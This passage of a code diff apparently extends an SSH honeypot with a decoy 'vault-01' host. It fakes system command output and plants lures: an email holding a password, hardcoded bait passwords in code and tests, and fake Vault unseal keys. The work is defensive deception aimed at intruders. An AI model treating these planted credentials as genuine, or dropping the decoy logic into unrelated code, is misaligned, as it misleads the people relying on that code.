+ 		fmt.Fprintf(&b, "root     pts/0        10.20.6.41       %s 14:17 - 14:52  (00:35)\n", t.Format("Mon Jan _2"))
+ 		up := time.Unix(fs.boot(), 0)
+@@ -949,7 +1043,7 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 		return nasLscpu, true, true
+ 	case "mount":
+ 		var b strings.Builder
+-		for _, l := range strings.Split(strings.TrimSpace(nasMounts), "\n") {
++		for _, l := range strings.Split(strings.TrimSpace(fs.box.mounts), "\n") {
+ 			f := strings.Fields(l)
+ 			fmt.Fprintf(&b, "%s on %s type %s (%s)\n", f[0], f[1], f[2], f[3])
+ 		}
+@@ -971,13 +1065,7 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 	case "ps":
+ 		return fs.nasPS(args, now), true, true
+ 	case "top":
+-		var b strings.Builder
+-		fmt.Fprintf(&b, "top -%s\nTasks: 208 total,   1 running, 207 sleeping,   0 stopped,   0 zombie\n%%Cpu(s):  0.1 us,  0.1 sy,  0.0 ni, 99.7 id,  0.1 wa,  0.0 hi,  0.0 si,  0.0 st\nMiB Mem :  31831.0 total,   1830.4 free,   1839.5 used,  29197.4 buff/cache\nMiB Swap:    976.0 total,    976.0 free,      0.0 used.  29991.4 avail Mem\n\n    PID USER      PR  NI    VIRT    RES    SHR S  %%CPU  %%MEM     TIME+ COMMAND\n", fs.upFor(now))
+-		for _, p := range fs.nasProcs("top") {
+-			name := strings.Trim(strings.Fields(p.cmd)[0], "[]")
+-			fmt.Fprintf(&b, "%7d %-8s  20   0 %7d %6d %6d %s %5s %5s   0:00.%02d %s\n", p.pid, p.user, p.vsz, p.rss, p.rss*2/3, p.st[:1], p.cpu, p.mem, p.pid%97, path.Base(name))
+-		}
+-		return b.String(), true, true
++		return fs.boxTop(now, "Tasks: 208 total,   1 running, 207 sleeping,   0 stopped,   0 zombie\n%Cpu(s):  0.1 us,  0.1 sy,  0.0 ni, 99.7 id,  0.1 wa,  0.0 hi,  0.0 si,  0.0 st\nMiB Mem :  31831.0 total,   1830.4 free,   1839.5 used,  29197.4 buff/cache\nMiB Swap:    976.0 total,    976.0 free,      0.0 used.  29991.4 avail Mem\n"), true, true
+ 	case "ip":
+ 		switch {
+ 		case strings.HasPrefix(first, "r"):
+@@ -1012,7 +1100,7 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 			fmt.Fprintf(&b, "LISTEN 0      128          0.0.0.0:%-5s      0.0.0.0:*    %s\n", p.port, p.prog)
+ 		}
+ 		if !strings.Contains(all, "l") {
+-			b.WriteString("ESTAB  0      0         10.20.0.12:22      10.20.4.15:51852\n")
++			b.WriteString("ESTAB  0      0         10.20.0.12:22      10.20.4.15:49210\nESTAB  0      0         10.20.0.12:22      10.20.4.15:51852\n")
+ 		}
+ 		return b.String(), true, true
+ 	case "which", "type", "command":
+@@ -1074,12 +1162,44 @@ func (fs *fakeFS) nasCmd(base string, args []string, stdin string) (out string,
+ 	return "", false, false
+ }
+ 
++// boxTop is top's first screen; head is what it says of the whole machine.
++func (fs *fakeFS) boxTop(now time.Time, head string) string {
++	var b strings.Builder
++	fmt.Fprintf(&b, "top -%s\n%s\n    PID USER      PR  NI    VIRT    RES    SHR S  %%CPU  %%MEM     TIME+ COMMAND\n", fs.upFor(now), head)
++	for _, p := range fs.nasProcs("top") {
++		name := strings.Fields(p.cmd)[0]
++		if name[0] == '[' {
++			name = strings.Trim(name, "[]")
++		} else {
++			name = path.Base(name)
++		}
++		fmt.Fprintf(&b, "%7d %-8s  20   0 %7d %6d %6d %s %5s %5s   0:00.%02d %s\n", p.pid, p.user, p.vsz, p.rss, p.rss*2/3, p.st[:1], p.cpu, p.mem, p.pid%97, name)
++	}
++	return b.String()
++}
++
++// adminHere is the line of the admin who never logs out of nas-01.
++func (fs *fakeFS) adminHere(cmd string) string {
++	switch {
++	case fs.box != nasBox:
++		return ""
++	case cmd == "w":
++		return "backup   pts/0    " + machine.LanIP + "       Dec13    2days  0.01s  0.01s -bash\n"
++	case cmd == "who":
++		return "backup   pts/0        2026-12-13 22:55 (" + machine.LanIP + ")\n"
++	}
++	return "backup   pts/0        " + machine.LanIP + "       Sun Dec 13 22:55   still logged in\n"
++}
++
+ func (fs *fakeFS) nasPS(args []string, now time.Time) string {
+ 	self := strings.TrimSpace("ps " + strings.Join(args, " "))
+ 	all := strings.Join(args, "")
+ 	var b strings.Builder
+ 	clock := func(p nasProc) string {
+-		if p.pid > 1000 {
++		switch {
++		case p.pid > 18000 && p.pid < 18100:
++			return "Dec13"
++		case p.pid > 1000:
+ 			return now.Format("15:04")
+ 		}
+ 		return time.Unix(fs.boot(), 0).Format("Jan02")
+@@ -1099,22 +1219,24 @@ func (fs *fakeFS) nasPS(args []string, now time.Time) string {
+ 				pp = 0
+ 			case strings.HasPrefix(p.cmd, "["):
+ 				pp = 2
+-			case p.pid == 21374:
+-				pp = 774
+-			case p.pid == 21380:
+-				pp = 21374
+-			case p.pid == 21388:
+-				pp = 21380
+-			case p.pid > 21388:
+-				pp = 21388
++			case p.pid == fs.box.shell || p.pid == 18031:
++				pp = fs.box.sshd
++			case p.pid == fs.box.shell+6 || p.pid == 18037:
++				pp = p.pid - 6
++			case p.pid == fs.box.shell+14:
++				pp = p.pid - 8
++			case p.pid == 18038:
++				pp = 18037
++			case p.pid > fs.box.shell+14:
++				pp = fs.box.shell + 14
+ 			}
+ 			fmt.Fprintf(&b, "%-8s %7d %7d  0 %s %-8s 00:00:00 %s\n", p.user, p.pid, pp, clock(p), p.tty, p.cmd)
+ 		}
+ 	default:
+ 		b.WriteString("    PID TTY          TIME CMD\n")
+ 		for _, p := range fs.nasProcs("ps") {
+-			if p.tty == "pts/0" {
+-				fmt.Fprintf(&b, "%7d pts/0    00:00:00 %s\n", p.pid, strings.TrimPrefix(path.Base(strings.Fields(p.cmd)[0]), "-"))
++			if p.tty == fs.box.tty {
++				fmt.Fprintf(&b, "%7d %s    00:00:00 %s\n", p.pid, p.tty, strings.TrimPrefix(path.Base(strings.Fields(p.cmd)[0]), "-"))
+ 			}
+ 		}
+ 	}
+@@ -1126,7 +1248,7 @@ func (fs *fakeFS) nasWhich(how string, names []string) (string, bool, bool) {
+ 	ok := len(names) > 0
+ 	for _, n := range names {
+ 		p := "/usr/bin/" + n
+-		if nasRootBins[n] {
++		if fs.box.sbin[n] {
+ 			p = "/usr/sbin/" + n
+ 		}
+ 		switch {
+@@ -1164,18 +1286,18 @@ func (fs *fakeFS) nasSystemctl(args []string, now time.Time) (string, bool, bool
+ 	if unit == "sshd" {
+ 		unit = "ssh"
+ 	}
+-	desc, known := nasUnits[unit]
++	desc, known := fs.box.units[unit]
+ 	switch verb {
+ 	case "", "list-units", "list-unit-files":
+ 		var names []string
+-		for n := range nasUnits {
++		for n := range fs.box.units {
+ 			names = append(names, n)
+ 		}
+ 		sort.Strings(names)
+ 		var b strings.Builder
+ 		b.WriteString("  UNIT                     LOAD   ACTIVE SUB     DESCRIPTION\n")
+ 		for _, n := range names {
+-			fmt.Fprintf(&b, "  %-24s loaded active running %s\n", n+".service", nasUnits[n])
++			fmt.Fprintf(&b, "  %-24s loaded active running %s\n", n+".service", fs.box.units[n])
+ 		}
+ 		return b.String(), true, true
+ 	case "is-active":
+diff --git a/internal/protocols/strategies/SSH/shellpid.go b/internal/protocols/strategies/SSH/shellpid.go
+index 932d049..638c9c3 100644
+--- a/internal/protocols/strategies/SSH/shellpid.go
++++ b/internal/protocols/strategies/SSH/shellpid.go
+@@ -33,6 +33,9 @@ func (fs *fakeFS) setSelf(pid, ppid int, comm string) {
+ 	}
+ 	leader := special("$", nil)
+ 	tty, front := 34816, pid // pts/0
++	if fs.nas && fs.box.tty == "pts/1" {
++		tty++
++	}
+ 	if !fs.interactive {
+ 		tty, front = 0, -1
+ 	}
+diff --git a/internal/protocols/strategies/SSH/thread.go b/internal/protocols/strategies/SSH/thread.go
+index 36317cd..ce0d2f9 100644
+--- a/internal/protocols/strategies/SSH/thread.go
++++ b/internal/protocols/strategies/SSH/thread.go
+@@ -29,6 +29,7 @@ var threadFixed = []struct{ pw, place string }{
+ 	{"Bk0ff1ce!Bitco1n", "btc"},
+ 	{"R3st0rePr0d!", "app"},
+ 	{threadSyncPW, "ps"},
++	{threadVaultPW, "nas"},
+ }
+ 
+ const (
+diff --git a/internal/protocols/strategies/SSH/thread_test.go b/internal/protocols/strategies/SSH/thread_test.go
+index ef4e415..6bcf999 100644
+--- a/internal/protocols/strategies/SSH/thread_test.go
++++ b/internal/protocols/strategies/SSH/thread_test.go
+@@ -46,7 +46,7 @@ func table(seen *[]string) func(string) (string, string) {
+ 		if seen != nil {
+ 			*seen = append(*seen, cmd)
+ 		}
+-		return "accounting Spr1ngtime!2024\nroot Bk0ff1ce!Maria22\nrpc Bk0ff1ce!Bitco1n\nurl mysql://billing:R3st0rePr0d!@db\nps --pass " + threadSyncPW + "\n", "table"
++		return "accounting Spr1ngtime!2024\nroot Bk0ff1ce!Maria22\nrpc Bk0ff1ce!Bitco1n\nurl mysql://billing:R3st0rePr0d!@db\nps --pass " + threadSyncPW + "\nops " + threadVaultPW + "\n", "table"
+ 	}
+ }
+ 
+diff --git a/internal/protocols/strategies/SSH/vault.go b/internal/protocols/strategies/SSH/vault.go
+new file mode 100644
+index 0000000..9903f9f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/vault.go
+@@ -0,0 +1,655 @@
++// ATLAS//ICE addition, not part of upstream Beelzebub.
++//
++// vault-01, the third fake machine: a small Debian that keeps the office's
++// secrets in a sealed vault. Its password is in a mail on the second one
++// (nas.go), whose ways it shares: no answer table, no AI, and what is not here
++// does not exist. Nothing leads on from it. The vault opens with three keys of
++// five; two can be found, and there is no third: it holds nothing at all.
++package SSH
++
++import (
++	"bytes"
++	"crypto/hmac"
++	"crypto/sha256"
++	"encoding/base64"
++	"encoding/hex"
++	"fmt"
++	"math/rand"
++	"strings"
++	"time"
++)
++
++const (
++	vaultUser      = "ops"
++	vaultUID       = 1000
++	vaultAddr      = "http://127.0.0.1:8200"
++	vaultShares    = 5
++	vaultThreshold = 3
++	vaultShareLen  = 33 // a 32-byte key and the number of the share
++
++	// ops's password on an installation without BAIT_SEED (thread.go)
++	threadVaultPW = "Qu1etHarb0r!21"
++)
++
++var vaultMachine = &machineProfile{
++	Hostname:   "vault-01",
++	FQDN:       "vault-01.office.lan",
++	Arch:       "x86_64",
++	KernelRel:  "6.1.0-18-amd64",
++	KernelVer:  "#1 SMP PREEMPT_DYNAMIC Debian 6.1.76-1 (2024-02-01)",
++	OSName:     "Linux",
++	OSIdent:    "GNU/Linux",
++	LanIP:      vaultIP,
++	LanIf:      "ens18",
++	WanIf:      "ens18",
++	WanMAC:     "bc:24:11:5e:90:21",
++	Cores:      2,
++	CoresSock:  2,
++	Sockets:    1,
++	Threads:    1,
++	CPUModel:   "Intel(R) Xeon(R) Silver 4310 CPU @ 2.10GHz",
++	MemTotalKB: 2014684,
++	MHz:        2095,
++	CacheKB:    18432,
++}
++
++var vaultBox = &innerBox{
++	m: vaultMachine, user: vaultUser, uid: vaultUID,
++	early: -(28*86400 + 5*3600 + 1310), // restarted four weeks after the first machine
++	bins: nameSet(`awk base64 basename bash cat chmod chown cp cut dash date dd df diff dirname du env find free grep gzip head hostname hostnamectl id
++		journalctl kill last less ln ls lsblk lscpu lsb_release md5sum mkdir mktemp more mount mv nano nohup nproc od passwd perl pgrep ping pkill ps readlink realpath rm rmdir
++		sed sh sha256sum sleep sort ss ssh stat strings su systemctl tail tar tee timeout top touch tr uname uniq uptime vault vi w wc who whoami which xargs apt apt-get dpkg ip
++		blkid fdisk useradd adduser userdel groupadd usermod chpasswd sshd`),
++	sbin:    nameSet(`blkid fdisk useradd adduser userdel groupadd usermod chpasswd sshd`),
++	tty:     "pts/0",
++	shell:   1874,
++	sshd:    561,
++	pids:    112,
++	load:    "0.00, 0.00, 0.00",
++	mounts:  vaultMounts,
++	maze:    "/\x00", // it has no archive
++	private: []string{"/opt/vault"},
++	units: map[string]string{
++		"ssh": "OpenBSD Secure Shell server", "cron": "Regular background program processing daemon", "vault": "\"HashiCorp Vault - A tool for managing secrets\"",
++		"dbus": "D-Bus System Message Bus", "systemd-logind": "User Login Management", "systemd-journald": "Journal Service", "systemd-udevd": "Rule-based Manager for Device Events and Files",
++	},
++	disks: []nasDisk{
++		{"udev", "devtmpfs", 986204, 0, "/dev"},
++		{"tmpfs", "tmpfs", 201472, 612, "/run"},
++		{"/dev/sda1", "ext4", 15421320, 1862408, "/"},
++		{"tmpfs", "tmpfs", 1007340, 0, "/dev/shm"},
++	},
++	procs: []nasProc{
++		{1, "root", "0.0", "0.6", 101984, 12440, "?", "Ss", "/sbin/init"},
++		{2, "root", "0.0", "0.0", 0, 0, "?", "S", "[kthreadd]"},
++		{3, "root", "0.0", "0.0", 0, 0, "?", "I<", "[rcu_gp]"},
++		{13, "root", "0.0", "0.0", 0, 0, "?", "S", "[ksoftirqd/0]"},
++		{14, "root", "0.0", "0.0", 0, 0, "?", "I", "[rcu_preempt]"},
++		{47, "root", "0.0", "0.0", 0, 0, "?", "S", "[kswapd0]"},
++		{182, "root", "0.0", "0.0", 0, 0, "?", "S", "[jbd2/sda1-8]"},
++		{221, "root", "0.0", "0.8", 32988, 16104, "?", "Ss", "/lib/systemd/systemd-journald"},
++		{244, "root", "0.0", "0.3", 26080, 6012, "?", "Ss", "/lib/systemd/systemd-udevd"},
++		{498, "root", "0.0", "0.1", 6612, 2596, "?", "Ss", "/usr/sbin/cron -f"},
++		{499, "message+", "0.0", "0.2", 9124, 4612, "?", "Ss", "/usr/bin/dbus-daemon --system --address=systemd: --nofork --nopidfile --systemd-activation --syslog-only"},
++		{503, "root", "0.0", "0.3", 25304, 7620, "?", "Ss", "/lib/systemd/systemd-logind"},
++		{512, "vault", "0.1", "14.2", 1412884, 286120, "?", "SLsl", "/usr/bin/vault server -config=/etc/vault.d/vault.hcl"},
++		{540, "root", "0.0", "0.0", 5868, 1008, "tty1", "Ss+", "/sbin/agetty -o -p -- \\u --noclear - linux"},
++		{561, "root", "0.0", "0.4", 15432, 9104, "?", "Ss", "sshd: /usr/sbin/sshd -D [listener] 0 of 10-100 startups"},
++	},
++}
++
++// the commands that differ: set here, as they lead back to the box
++func init() { vaultBox.cmd = (*fakeFS).vaultBoxCmd }
++
++// ---------------- files ----------------
++
++const vaultHistory = `vault status
++vault operator unseal
++vault status
++cat NOTES.txt
++exit
++`
++
++const vaultNotes = `vault-01
++
++- the restore keys and the ops key are in the vault, nowhere else
++- it seals itself at every restart: three shares of five open it
++- this machine keeps share 4 (unseal-4.txt), share 2 is with the backups on nas-01
++- vault operator unseal, once per share
++`
++
++const vaultHCL = `ui            = false
++disable_mlock = false
++cluster_name  = "office"
++
++storage "file" {
++  path = "/opt/vault/data"
++}
++
++listener "tcp" {
++  address     = "127.0.0.1:8200"
++  tls_disable = 1
++}
++`
++
++const vaultMounts = `sysfs /sys sysfs rw,nosuid,nodev,noexec,relatime 0 0
++proc /proc proc rw,nosuid,nodev,noexec,relatime 0 0
++udev /dev devtmpfs rw,nosuid,relatime,size=986204k,nr_inodes=246551,mode=755,inode64 0 0
++devpts /dev/pts devpts rw,nosuid,noexec,relatime,gid=5,mode=620,ptmxmode=000 0 0
++tmpfs /run tmpfs rw,nosuid,nodev,noexec,relatime,size=201472k,mode=755,inode64 0 0
++/dev/sda1 / ext4 rw,relatime,errors=remount-ro 0 0
++tmpfs /dev/shm tmpfs rw,nosuid,nodev,inode64 0 0
++`
++
++const vaultMeminfo = `MemTotal:        2014684 kB
++MemFree:         1021840 kB
++MemAvailable:    1498216 kB
++Buffers:           48212 kB
++Cached:           512104 kB
++SwapCached:            0 kB
++Active:           214560 kB
++Inactive:         398120 kB
++SwapTotal:             0 kB
++SwapFree:              0 kB
++Dirty:                12 kB
++Writeback:             0 kB
++AnonPages:         52408 kB
++Mapped:            91204 kB
++Shmem:               612 kB
++Slab:              61044 kB
++`
++
++// vaultMail is how the password gets to nas-01: ops writes to the user whose
++// jobs need it. The thread's place "nas".
++func vaultMail(pw string, at time.Time) string {
++	return "From ops@example.com " + at.Format("Mon Jan _2 15:04:05 2006") + `
++Return-Path: <ops@example.com>
++Date: ` + at.Format("Mon, 02 Jan 2006 15:04:05 -0700") + `
++From: ops <ops@example.com>
++To: backup@example.com
++Subject: vault-01: new password
++Content-Type: text/plain; charset=utf-8
++
++Hi,
++
++vault-01 was restarted for the updates and its passwords were changed.
++The restore job needs the new one:
++
++  ssh ops@10.20.0.21
++  password: ` + pw + `
++
++It is the same from the office server. Share 2 stays where it was,
++in /backup/keys.
++
++ops
++
++`
++}
++
++// vaultPassword is what opens vault-01 for whoever finds owner's things.
++func vaultPassword(owner string) string {
++	if pw := baitPW(baitSeed(), owner, "nas"); pw != "" {
++		return pw
++	}
++	return threadVaultPW
++}
++
++// vaultShare is one of the two keys that can be found: like a real one to look
++// at, and part of nothing.
++func vaultShare(owner string, n byte) string {
++	h := hmac.New(sha256.New, []byte("atlas unseal "+baitSeed()))
++	fmt.Fprintf(h, "%s|%d", owner, n)
++	return base64.StdEncoding.EncodeToString(append(h.Sum(nil), n))
++}
++
++func vaultShareFile(owner string, n byte) string {
++	return fmt.Sprintf("Unseal Key %d: %s\n", n, vaultShare(owner, n))
++}
++
++// newVault builds the machine.
++func newVault(owner string) *fakeFS {
++	now := time.Now()
++	fs := &fakeFS{
++		m: vaultMachine, nas: true, box: vaultBox, whose: owner, user: vaultUser, cwd: "/home/" + vaultUser,
++		ents: map[string]*fakeEnt{}, born: now.Unix(), nextPid: 1900 + rand.Intn(60),
++		vars: shellVars(vaultUser, vaultMachine), pw: map[string]string{vaultUser: vaultPassword(owner), "root": ""},
++	}
++	const old = 21000000
++	up := fs.boot()
++	dir := func(p string, mt int64) { fs.ents[p] = &fakeEnt{dir: true, size: 4096, mt: mt} }
++	put := func(p, data string, mt int64) {
++		fs.ents[p] = &fakeEnt{data: data, size: int64(len(data)), mt: mt}
++	}
++	blob := func(p string, size, mt int64) { fs.ents[p] = &fakeEnt{bin: true, size: size, mt: mt} }
++	then := now.Unix() - old
++	for d := range sysDirs {
++		if d != "/etc/nginx" && d != "/snap" && d != "/etc/sudoers.d" && d != "/libx32" {
++			dir(d, then)
++		}
++	}
++	for _, d := range []string{"/root", "/root/.ssh", "/home/ops", "/home/ops/.ssh", "/etc/vault.d", "/opt/vault", "/opt/vault/data"} {
++		dir(d, then)
++	}
++	for _, h := range []string{"/root", "/home/ops"} {
++		blob(h+"/.bashrc", 3526, then)
++		blob(h+"/.profile", 807, then)
++	}
++	blob("/home/ops/.bash_logout", 220, then)
++	put("/home/ops/.bash_history", vaultHistory, up+1310)
++	put("/home/ops/NOTES.txt", vaultNotes, then+86400)
++	put("/home/ops/unseal-4.txt", vaultShareFile(owner, 4), then+3600)
++	fs.ents["/home/ops/unseal-4.txt"].mode = "-rw-------"
++	put("/etc/vault.d/vault.hcl", vaultHCL, then+1800)
++	for p, data := range map[string]string{
++		"/etc/os-release":         nasOSRelease,
++		"/etc/debian_version":     "12.5\n",
++		"/etc/issue":              "Debian GNU/Linux 12 \\n \\l\n\n",
++		"/etc/motd":               "vault-01 - office key vault. Authorized use only.\n",
++		"/etc/hostname":           "vault-01\n",
++		"/etc/hosts":              "127.0.0.1\tlocalhost\n127.0.1.1\tvault-01.office.lan\tvault-01\n\n10.20.4.15\toffice\n10.20.0.12\tnas-01.office.lan\tnas-01\n",
++		"/etc/resolv.conf":        "search office.lan\nnameserver 10.20.0.53\n",
++		"/etc/passwd":             strings.Split(nasPasswd, "backup:x:34")[0] + "backup:x:34:34:backup:/var/backups:/usr/sbin/nologin\nnobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin\nsystemd-network:x:998:998:systemd Network Management:/:/usr/sbin/nologin\nmessagebus:x:100:107::/nonexistent:/usr/sbin/nologin\nsshd:x:101:65534::/run/sshd:/usr/sbin/nologin\nops:x:1000:1000:ops,,,:/home/ops:/bin/bash\nvault:x:996:996::/home/vault:/bin/false\n",
++		"/etc/group":              "root:x:0:\ndaemon:x:1:\nadm:x:4:\nsudo:x:27:\nbackup:x:34:\nusers:x:100:\nnogroup:x:65534:\nmessagebus:x:107:\nops:x:1000:\nvault:x:996:\n",
++		"/etc/shadow":             "",
++		"/etc/fstab":              "UUID=a27c4d19-6f3e-4b80-8d51-0c9e72f4b6a3 /         ext4 errors=remount-ro 0 1\n",
++		"/etc/network/interfaces": "source /etc/network/interfaces.d/*\n\nauto lo\niface lo inet loopback\n\nauto ens18\niface ens18 inet static\n\taddress 10.20.0.21/16\n\tgateway 10.20.0.1\n",
++		"/etc/ssh/sshd_config":    "Include /etc/ssh/sshd_config.d/*.conf\nPermitRootLogin no\nKbdInteractiveAuthentication no\nUsePAM yes\nX11Forwarding no\nAllowTcpForwarding no\nPrintMotd no\nAcceptEnv LANG LC_*\nSubsystem sftp /usr/lib/openssh/sftp-server\n",
++		"/etc/crontab":            "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n\n17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly\n",
++		"/etc/apt/sources.list":   "deb http://deb.debian.org/debian bookworm main\ndeb http://security.debian.org/debian-security bookworm-security main\n",
++		"/etc/shells":             "/bin/sh\n/bin/bash\n/usr/bin/bash\n/bin/dash\n",
++		"/etc/profile":            "# /etc/profile: system-wide .profile file for the Bourne shell (sh(1))\n",
++		"/etc/profile.d/vault.sh": "export VAULT_ADDR=" + vaultAddr + "\n",
++	} {
++		put(p, data, then)
++	}
++	fs.ents["/etc/shadow"].size = 742
++	for b := range vaultBox.bins {
++		p := "/usr/bin/" + b
++		if vaultBox.sbin[b] {
++			p = "/usr/sbin/" + b
++		}
++		fs.ents[p] = &fakeEnt{bin: true, exec: true, size: 14000 + int64(fnv32("nas|"+b)%300000), mt: then}
++	}
++	fs.ents["/usr/bin/vault"].size = 379142896
++	for p, size := range map[string]int64{"/var/log/auth.log": 18204, "/var/log/syslog": 90112, "/var/log/wtmp": 384 * 41, "/var/log/btmp": 0, "/var/log/lastlog": 292292} {
++		blob(p, size, now.Unix()-2220)
++	}
++
++	fs.seedProc()
++	fs.ents["/proc/net/tcp"].data = `  sl  local_address rem_address   st tx_queue rx_queue tr tm->when retrnsmt   uid  timeout inode
++   0: 0100007F:2008 00000000:0000 0A 00000000:00000000 00:00000000 00000000   996        0 14022 1 0000000000000000 100 0 0 10 0
++   1: 00000000:0016 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 13874 1 0000000000000000 100 0 0 10 0
++`
++	fs.ents["/proc/net/dev"].data = `Inter-|   Receive                                                |  Transmit
++ face |bytes    packets errs drop fifo frame compressed multicast|bytes    packets errs drop fifo colls carrier compressed
++    lo:  9204112   82140    0    0    0     0          0         0  9204112   82140    0    0    0     0       0          0
++ ens18: 81240912  610288    0    0    0     0          0         0  6120448   41902    0    0    0     0       0          0
++`
++	for p, data := range map[string]string{
++		"/proc/version":     "Linux version 6.1.0-18-amd64 (debian-kernel@lists.debian.org) (gcc-12 (Debian 12.2.0-14) 12.2.0, GNU ld (GNU Binutils for Debian) 2.40) " + vaultMachine.KernelVer + "\n",
++		"/proc/meminfo":     vaultMeminfo,
++		"/proc/mounts":      vaultMounts,
++		"/proc/loadavg":     "0.00 0.00 0.00 1/118 1888\n",
++		"/proc/cmdline":     "BOOT_IMAGE=/boot/vmlinuz-6.1.0-18-amd64 root=UUID=a27c4d19-6f3e-4b80-8d51-0c9e72f4b6a3 ro quiet\n",
++		"/proc/swaps":       "Filename\t\t\t\tType\t\tSize\t\tUsed\t\tPriority\n",
++		"/proc/self/status": "Name:\tcat\nUmask:\t0022\nState:\tR (running)\nPPid:\t1888\nThreads:\t1\nSeccomp:\t0\n",
++		"/proc/1/cmdline":   "/sbin/init",
++		"/proc/1/comm":      "systemd\n",
++		"/proc/1/cgroup":    "0::/init.scope\n",
++	} {
++		fs.ents[p] = &fakeEnt{data: data, mt: up}
++	}
++	for _, d := range []string{"/proc", "/proc/net", "/proc/self", "/proc/1"} {
++		fs.ents[d] = &fakeEnt{dir: true, mt: up}
++	}
++	fs.last = map[string]string{vaultUser: lastLogin(time.Unix(up+1240, 0), nasIP)}
++	return fs
++}
++
++func vaultOwned(p string) (int, string, int, string, bool) {
++	under := func(d string) bool { return p == d || strings.HasPrefix(p, d+"/") }
++	switch {
++	case under("/home/ops"):
++		return vaultUID, vaultUser, vaultUID, vaultUser, true
++	case under("/opt/vault"), under("/etc/vault.d"):
++		return 996, "vault", 996, "vault", true
++	}
++	return 0, "", 0, "", false
++}
++
++// ---------------- what the machine says of itself ----------------
++
++const vaultLscpu = `Architecture:            x86_64
++  CPU op-mode(s):        32-bit, 64-bit
++  Address sizes:         46 bits physical, 57 bits virtual
++  Byte Order:            Little Endian
++CPU(s):                  2
++  On-line CPU(s) list:   0,1
++Vendor ID:               GenuineIntel
++  Model name:            Intel(R) Xeon(R) Silver 4310 CPU @ 2.10GHz
++    CPU family:          6
++    Model:               106
++    Thread(s) per core:  1
++    Core(s) per socket:  2
++    Socket(s):           1
++    Stepping:            6
++    BogoMIPS:            4190.15
++Virtualization features: 
++  Hypervisor vendor:     KVM
++  Virtualization type:   full
++Caches (sum of all):     
++  L1d:                   64 KiB (2 instances)
++  L1i:                   64 KiB (2 instances)
++  L2:                    8 MiB (2 instances)
++  L3:                    18 MiB (1 instance)
++NUMA:                    
++  NUMA node(s):          1
++  NUMA node0 CPU(s):     0,1
++`
++
++const vaultIPAddr = `1: lo: <LOOPBACK,UP,LOWER_UP> mtu 65536 qdisc noqueue state UNKNOWN group default qlen 1000
++    link/loopback 00:00:00:00:00:00 brd 00:00:00:00:00:00
++    inet 127.0.0.1/8 scope host lo
++       valid_lft forever preferred_lft forever
++2: ens18: <BROADCAST,MULTICAST,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UP group default qlen 1000
++    link/ether bc:24:11:5e:90:21 brd ff:ff:ff:ff:ff:ff
++    altname enp0s18
++    inet 10.20.0.21/16 brd 10.20.255.255 scope global ens18
++       valid_lft forever preferred_lft forever
++`
++
++// vaultBoxCmd answers what differs from nas-01 (nasCmd). hit=false: the rest.
++func (fs *fakeFS) vaultBoxCmd(base string, args []string, stdin string) (out string, ok, hit bool) {
++	now, first, all := time.Now(), at(args, 0), strings.Join(args, "")
++	switch base {
++	case "vault":
++		return fs.vaultCmd(args, stdin)
++	case "last":
++		up := time.Unix(fs.boot(), 0)
++		in := up.Add(1240 * time.Second)
++		return fmt.Sprintf("ops      pts/0        %-16s %s   still logged in\nops      pts/0        %-16s %s - %s  (00:03)\nreboot   system boot  6.1.0-18-amd64   %s   still running\n\nwtmp begins %s\n",
++			fs.cameFrom(), now.Format("Mon Jan _2 15:04"), nasIP, in.Format("Mon Jan _2 15:04"), in.Add(3*time.Minute).Format("15:04"),
++			up.Format("Mon Jan _2 15:04"), time.Unix(fs.boot()-9000000, 0).Format("Mon Jan _2 15:04:05 2006")), true, true
++	case "free":
++		vals := []any{2014684, 516468, 1021840, 612, 621360, 1498216, 0, 0, 0}
++		switch {
++		case strings.Contains(first, "h"):
++			vals = []any{"1.9Gi", "504Mi", "997Mi", "612Ki", "606Mi", "1.4Gi", "0B", "0B", "0B"}
++		case strings.Contains(first, "m"):
++			vals = []any{1967, 504, 997, 0, 606, 1463, 0, 0, 0}
++		case strings.Contains(first, "g"):
++			vals = []any{1, 0, 0, 0, 0, 1, 0, 0, 0}
++		}
++		return fmt.Sprintf("               total        used        free      shared  buff/cache   available\nMem:     %11v %11v %11v %11v %11v %11v\nSwap:    %11v %11v %11v\n", vals...), true, true
++	case "du":
++		return "", false, false
++	case "lsblk":
++		return "NAME   MAJ:MIN RM SIZE RO TYPE MOUNTPOINTS\nsda      8:0    0  15G  0 disk \n└─sda1   8:1    0  15G  0 part /\nsr0     11:0    1 1024M  0 rom  \n", true, true
++	case "lscpu":
++		return vaultLscpu, true, true
++	case "hostnamectl":
++		return " Static hostname: vault-01\n       Icon name: computer-vm\n         Chassis: vm\n      Machine ID: e61f0b7c94d24a3f8b5d1c70a92e4f38\n         Boot ID: 2f7a5d0e81c64b93a4e6d9087b13c5fa\n  Virtualization: kvm\nOperating System: Debian GNU/Linux 12 (bookworm)\n          Kernel: Linux 6.1.0-18-amd64\n    Architecture: x86-64\n Hardware Vendor: QEMU\n  Hardware Model: Standard PC _i440FX + PIIX, 1996_\n", true, true
++	case "ip":
++		switch {
++		case strings.HasPrefix(first, "r"):
++			return "default via 10.20.0.1 dev ens18 onlink \n10.20.0.0/16 dev ens18 proto kernel scope link src 10.20.0.21 \n", true, true
++		case strings.HasPrefix(first, "n"):
++			return fs.cameFrom() + " dev ens18 lladdr " + map[bool]string{true: nasMachine.WanMAC, false: "ac:1f:6b:8c:2d:4f"}[fs.cameFrom() == nasIP] + " REACHABLE\n10.20.0.1 dev ens18 lladdr 84:16:f9:02:11:01 STALE\n", true, true
++		case strings.HasPrefix(first, "l"):
++			var b strings.Builder
++			for _, l := range strings.Split(vaultIPAddr, "\n") {
++				if l != "" && !strings.Contains(l, "inet ") && !strings.Contains(l, "valid_lft") {
++					b.WriteString(l + "\n")
++				}
++			}
++			return b.String(), true, true
++		case first == "-br" || first == "-brief":
++			return "lo               UNKNOWN        127.0.0.1/8 \nens18            UP             10.20.0.21/16 \n", true, true
++		case first == "":
++			return "", false, false
++		}
++		return vaultIPAddr, true, true
++	case "ss":
++		var b strings.Builder
++		b.WriteString("State  Recv-Q Send-Q Local Address:Port   Peer Address:PortProcess\n")
